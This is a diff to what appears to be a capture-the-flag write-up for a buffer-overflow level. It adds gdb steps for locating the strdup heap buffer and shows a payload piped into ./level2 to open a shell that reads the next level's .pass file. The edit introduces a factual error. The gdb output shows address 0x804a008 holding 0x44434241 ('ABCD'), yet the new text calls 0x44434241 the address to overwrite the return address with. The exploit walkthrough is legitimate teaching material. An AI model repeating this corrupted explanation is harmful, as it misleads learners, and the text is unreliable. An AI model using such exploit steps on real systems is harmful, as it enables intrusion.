@@ -130,7 +130,7 @@ disassemble main
 >    0x0804852a <+86>:  mov    %eax,(%esp)
 >    0x0804852d <+89>:  call   0x80483f0 <puts@plt>
 >    0x08048532 <+94>:  lea    -0x4c(%ebp),%eax
->    0x08048535 <+97>:  mov    %eax,(%esp)
+>    0x08048535 <+97>:  mov    %eax,(%esp)            ; buffer for strdup
 >    0x08048538 <+100>: call   0x80483e0 <strdup@plt>
 >    0x0804853d <+105>: leave  
 >    0x0804853e <+106>: ret    
@@ -158,13 +158,19 @@ disassemble main
 
 And to have the address of `strdup` value we can use `gdb` to find it:
 ```bash
-gdb -q level2
+echo -ne "ABCD" > /tmp/a && gdb -q level2
 b strdup
-run < .bashrc
+run < /tmp/a
 finish
 x $eax
 ```
-that display `0x0804a008` as the address of `strdup` value.
+
+```
+(gdb) x $eax
+0x804a008:	0x44434241
+```
+
+the address of `strdup` value is `0x44434241`. That's mean we can use this address to overwrite the return address and execute our shellcode.
 
 #### Step 5:
 
@@ -188,9 +194,10 @@ cat /tmp/a - | ./level2
 
 And inside the program:
 ```bash
-cat /home/user/level3/.pass #this will be run by the /bin/sh command
-492deb0e7d14c4b5695173cca843c4384fe52d0857c2b0718e1a521a4d33ec02
+cat /home/user/level3/.pass
 ```
+
+And we have the flag!
 
 <br>
 
